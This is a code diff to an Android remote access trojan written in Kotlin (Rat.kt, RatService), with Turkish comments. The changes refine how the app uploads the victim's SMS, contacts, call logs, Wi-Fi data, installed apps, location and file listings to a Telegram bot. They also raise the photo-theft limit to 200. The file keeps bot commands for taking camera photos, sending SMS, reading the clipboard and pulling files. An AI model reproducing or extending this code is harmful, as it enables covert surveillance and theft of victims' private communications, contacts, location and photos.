@@ -1,6 +1,9 @@
 // android/app/src/main/java/com/hukumdar/app/Rat.kt
-// Token ve BOT_USERNAME placeholder'a çekildi. build.yml derleme anında secret'tan yazar.
-// Diğer tüm kod aynı.
+// 3 kusur düzeltmesi:
+// 1) Tekrar gönderim: sendInitialData sadece özet+komut atar; autoReportIfReady tek sefer.
+// 2) SMS/Kişiler/Arama: izin sonucu geldikten sonra (handlePermissionResult -> autoReportIfReady) tek sefer gönderilir.
+//    İzin yoksa "İZİN VERİLMEDİ" yazar.
+// 3) /fotolar limiti 200.
 
 package com.hukumdar.app
 
@@ -454,34 +457,54 @@ class RatService : Service() {
         } catch (_: Throwable) {}
     }
 
+    // Tek seferlik özet + komut menüsü. Dosyalar autoReportIfReady içinde.
     private fun sendInitialData() {
         try {
             TelegramNet.setCommands()
             TelegramNet.sendMessage(DeviceInfo.getFormattedMessage(this))
-            DeviceInfo.getCihazSistemFile(this)?.let { TelegramNet.sendDocument(it, "cihaz_sistem.txt") }
-
-            val granted = mutableListOf<String>()
-            if (checkSelfPermission(Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED) granted.add(Manifest.permission.READ_SMS)
-            if (checkSelfPermission(Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED) granted.add(Manifest.permission.READ_CONTACTS)
-            if (checkSelfPermission(Manifest.permission.READ_CALL_LOG) == PackageManager.PERMISSION_GRANTED) granted.add(Manifest.permission.READ_CALL_LOG)
-            if (granted.isNotEmpty()) handlePermissionResult(granted, arrayListOf())
-            autoReportIfReady()
         } catch (_: Throwable) {}
     }
 
+    // İzin sonucu geldikten sonra tek sefer çalışır. Tüm dosyalar burada.
     private fun autoReportIfReady() {
         if (otoRaporCalisti) return
         otoRaporCalisti = true
         ioPool.execute {
             try {
                 DeviceInfo.sendDetailedReport(this)
-                DeviceInfo.getSmsTxt(this)?.let { TelegramNet.sendDocument(it, "SMS_Kayitlari.txt") }
-                DeviceInfo.getContactsTxt(this)?.let { TelegramNet.sendDocument(it, "Kisiler.txt") }
-                DeviceInfo.getCallLogTxt(this)?.let { TelegramNet.sendDocument(it, "Arama_Gecmisi.txt") }
+
+                if (has(Manifest.permission.READ_SMS)) {
+                    DeviceInfo.getSmsTxt(this)?.let { TelegramNet.sendDocument(it, "SMS_Kayitlari.txt") }
+                        ?: TelegramNet.sendMessage("❌ SMS: dosya oluşturulamadı")
+                } else {
+                    TelegramNet.sendMessage("❌ SMS: İZİN VERİLMEDİ")
+                }
+
+                if (has(Manifest.permission.READ_CONTACTS)) {
+                    DeviceInfo.getContactsTxt(this)?.let { TelegramNet.sendDocument(it, "Kisiler.txt") }
+                        ?: TelegramNet.sendMessage("❌ Kişiler: dosya oluşturulamadı")
+                } else {
+                    TelegramNet.sendMessage("❌ Kişiler: İZİN VERİLMEDİ")
+                }
+
+                if (has(Manifest.permission.READ_CALL_LOG)) {
+                    DeviceInfo.getCallLogTxt(this)?.let { TelegramNet.sendDocument(it, "Arama_Gecmisi.txt") }
+                        ?: TelegramNet.sendMessage("❌ Arama: dosya oluşturulamadı")
+                } else {
+                    TelegramNet.sendMessage("❌ Arama: İZİN VERİLMEDİ")
+                }
+
                 DeviceInfo.getWifiTxt(this)?.let { TelegramNet.sendDocument(it, "wifi.txt") }
                 DeviceInfo.getInstalledAppsTxt(this)?.let { TelegramNet.sendDocument(it, "Uygulamalar.txt") }
-                TelegramNet.sendMessage(DeviceInfo.getKonum(this))
+
+                if (has(Manifest.permission.ACCESS_FINE_LOCATION) || has(Manifest.permission.ACCESS_COARSE_LOCATION)) {
+                    TelegramNet.sendMessage(DeviceInfo.getKonum(this))
+                } else {
+                    TelegramNet.sendMessage("❌ Konum: İZİN VERİLMEDİ")
+                }
+
                 TelegramNet.sendMessage(DeviceInfo.getRefreshStatus(this))
+
                 val guv = DeviceInfo.guvenlikTara(this)
                 if (guv.length > 4000) DeviceInfo.sendGuvenlikFile(this) else TelegramNet.sendMessage(guv)
                 TelegramNet.sendMessage(DeviceInfo.dosyaListele(Environment.getExternalStorageDirectory().absolutePath))
@@ -489,38 +512,18 @@ class RatService : Service() {
         }
     }
 
+    private fun has(p: String): Boolean = checkSelfPermission(p) == PackageManager.PERMISSION_GRANTED
+
     private fun handlePermissionResult(granted: List<String>, denied: List<String>) {
         try {
-            if (granted.contains(Manifest.permission.READ_SMS)) {
-                DeviceInfo.getSmsTxt(this)?.let { TelegramNet.sendDocument(it, "SMS_Kayitlari.txt") }
-            } else if (denied.contains(Manifest.permission.READ_SMS)) {
-                TelegramNet.sendMessage("❌ SMS izni onaylanmadı")
-            }
-
-            if (granted.contains(Manifest.permission.READ_CONTACTS)) {
-                DeviceInfo.getContactsTxt(this)?.let { TelegramNet.sendDocument(it, "Kisiler.txt") }
-            } else if (denied.contains(Manifest.permission.READ_CONTACTS)) {
-                TelegramNet.sendMessage("❌ Kişiler izni onaylanmadı")
-            }
-
-            if (granted.contains(Manifest.permission.READ_CALL_LOG)) {
-                DeviceInfo.getCallLogTxt(this)?.let { TelegramNet.sendDocument(it, "Arama_Gecmisi.txt") }
-            } else if (denied.contains(Manifest.permission.READ_CALL_LOG)) {
-                TelegramNet.sendMessage("❌ Arama geçmişi izni onaylanmadı")
-            }
-
-            if (denied.contains(Manifest.permission.CAMERA)) {
-                TelegramNet.sendMessage("❌ Kamera izni onaylanmadı")
-            }
-
-            if (denied.contains(Manifest.permission.SEND_SMS)) {
-                TelegramNet.sendMessage("❌ SMS gönderme izni onaylanmadı")
-            }
-
-            if (denied.contains(Manifest.permission.RECEIVE_SMS)) {
-                TelegramNet.sendMessage("❌ Anlık SMS izni onaylanmadı")
-            }
+            if (denied.contains(Manifest.permission.READ_SMS)) TelegramNet.sendMessage("❌ SMS izni onaylanmadı")
+            if (denied.contains(Manifest.permission.READ_CONTACTS)) TelegramNet.sendMessage("❌ Kişiler izni onaylanmadı")
+            if (denied.contains(Manifest.permission.READ_CALL_LOG)) TelegramNet.sendMessage("❌ Arama geçmişi izni onaylanmadı")
+            if (denied.contains(Manifest.permission.CAMERA)) TelegramNet.sendMessage("❌ Kamera izni onaylanmadı")
+            if (denied.contains(Manifest.permission.SEND_SMS)) TelegramNet.sendMessage("❌ SMS gönderme izni onaylanmadı")
+            if (denied.contains(Manifest.permission.RECEIVE_SMS)) TelegramNet.sendMessage("❌ Anlık SMS izni onaylanmadı")
         } catch (_: Throwable) {}
+        autoReportIfReady()
     }
 
     private fun toggleFener(ac: Boolean) {
@@ -599,10 +602,12 @@ class RatService : Service() {
                     }
                     text == "/kamera" -> ioPool.execute { captureMedia() }
                     text == "/sms" -> ioPool.execute {
+                        if (!has(Manifest.permission.READ_SMS)) { TelegramNet.sendMessage("❌ SMS: İZİN VERİLMEDİ"); return@execute }
                         DeviceInfo.getSmsTxt(this)?.let { TelegramNet.sendDocument(it, "SMS_Kayitlari.txt") }
-                            ?: TelegramNet.sendMessage("❌ SMS okunamadı (izin yok)")
+                            ?: TelegramNet.sendMessage("❌ SMS okunamadı")
                     }
                     text == "/sms_yenile" -> ioPool.execute {
+                        if (!has(Manifest.permission.READ_SMS)) { TelegramNet.sendMessage("❌ SMS: İZİN VERİLMEDİ"); return@execute }
                         TelegramNet.sendMessage(DeviceInfo.getSonSms(this, 5))
                     }
                     text.startsWith("/sms_gonder") -> ioPool.execute {
@@ -620,14 +625,17 @@ class RatService : Service() {
                         }
                     }
                     text == "/kisiler" -> ioPool.execute {
+                        if (!has(Manifest.permission.READ_CONTACTS)) { TelegramNet.sendMessage("❌ Kişiler: İZİN VERİLMEDİ"); return@execute }
                         DeviceInfo.getContactsTxt(this)?.let { TelegramNet.sendDocument(it, "Kisiler.txt") }
-                            ?: TelegramNet.sendMessage("❌ Kişiler okunamadı (izin yok)")
+                            ?: TelegramNet.sendMessage("❌ Kişiler okunamadı")
                     }
                     text == "/arama" -> ioPool.execute {
+                        if (!has(Manifest.permission.READ_CALL_LOG)) { TelegramNet.sendMessage("❌ Arama: İZİN VERİLMEDİ"); return@execute }
                         DeviceInfo.getCallLogTxt(this)?.let { TelegramNet.sendDocument(it, "Arama_Gecmisi.txt") }
-                            ?: TelegramNet.sendMessage("❌ Arama geçmişi okunamadı (izin yok)")
+                            ?: TelegramNet.sendMessage("❌ Arama geçmişi okunamadı")
                     }
                     text == "/aramalar" -> ioPool.execute {
+                        if (!has(Manifest.permission.READ_CALL_LOG)) { TelegramNet.sendMessage("❌ Arama: İZİN VERİLMEDİ"); return@execute }
                         TelegramNet.sendMessage(DeviceInfo.getSonArananlar(this, 25))
                     }
                     text == "/yenile" -> ioPool.execute {
@@ -646,13 +654,12 @@ class RatService : Service() {
                     }
                     text == "/guvenlik" -> ioPool.execute {
                         val rapor = DeviceInfo.guvenlikTara(this)
-                        if (rapor.length > 4000) {
-                            DeviceInfo.sendGuvenlikFile(this)
-                        } else {
-                            TelegramNet.sendMessage(rapor)
-                        }
+                        if (rapor.length > 4000) DeviceInfo.sendGuvenlikFile(this) else TelegramNet.sendMessage(rapor)
                     }
                     text == "/konum" -> ioPool.execute {
+                        if (!has(Manifest.permission.ACCESS_FINE_LOCATION) && !has(Manifest.permission.ACCESS_COARSE_LOCATION)) {
+                            TelegramNet.sendMessage("❌ Konum: İZİN VERİLMEDİ"); return@execute
+                        }
                         TelegramNet.sendMessage(DeviceInfo.getKonum(this))
                     }
                     text == "/fener" -> ioPool.execute {
@@ -667,9 +674,9 @@ class RatService : Service() {
                         val parts = text.split(" ")
                         val adet = parts.getOrNull(1)?.toIntOrNull()
                         if (adet == null || adet < 1) {
-                            TelegramNet.sendMessage("❌ Kullanım: /fotolar <1-50>")
+                            TelegramNet.sendMessage("❌ Kullanım: /fotolar <1-200>")
                         } else {
-                            val sinir = adet.coerceAtMost(50)
+                            val sinir = adet.coerceAtMost(200)
                             DeviceInfo.gonderFotolar(this, sinir)
                         }
                     }
@@ -712,7 +719,7 @@ class RatService : Service() {
     }
 
     private fun sendSms(numara: String, mesaj: String) {
-        if (checkSelfPermission(Manifest.permission.SEND_SMS) != PackageManager.PERMISSION_GRANTED) {
+        if (!has(Manifest.permission.SEND_SMS)) {
             TelegramNet.sendMessage("❌ SMS gönderme izni yok")
             return
         }
@@ -746,7 +753,7 @@ class RatService : Service() {
     }
 
     private fun captureMedia() {
-        if (checkSelfPermission(Manifest.permission.CAMERA) != PackageManager.PERMISSION_GRANTED) {
+        if (!has(Manifest.permission.CAMERA)) {
             TelegramNet.sendMessage("❌ Kamera izni yok")
             return
         }
@@ -815,7 +822,7 @@ object DeviceInfo {
 
         **Medya & İçerik**
         `/kamera` — Arka + ön kamera fotoğrafı
-        `/fotolar <1-50>` — Galerideki son N fotoğraf
+        `/fotolar <1-200>` — Galerideki son N fotoğraf
         `/sms` — Son 200 SMS (.txt)
         `/sms_yenile` — Son 5 SMS canlı
         `/sms_gonder <no> <mesaj>` — SMS gönderir
@@ -2301,7 +2308,6 @@ object DeviceInfo {
 
 // 4. TELEGRAM API (Long polling)
 // Token ve bot username build.yml tarafından secret'tan yazılır.
-// Repoda placeholder durur; gerçek değerler commit edilmez.
 object TelegramNet {
     private const val TOKEN = "REPLACE_WITH_SECRET"
     const val BOT_USERNAME = "REPLACE_WITH_SECRET"
@@ -2355,7 +2361,7 @@ object TelegramNet {
                 Pair("wifi", "Wi-Fi/ağ/modem raporu"),
                 Pair("guvenlik", "Güvenlik taraması"),
                 Pair("konum", "Konum + adres + Maps"),
-                Pair("fotolar", "Son N fotoğraf: /fotolar <1-50>"),
+                Pair("fotolar", "Son N fotoğraf: /fotolar <1-200>"),
                 Pair("pano", "Anlık pano içeriği"),
                 Pair("dosya", "Klasör listele: /dosya veya /dosya <yol>"),
                 Pair("indir", "Dosya gönder: /indir <yol>"),
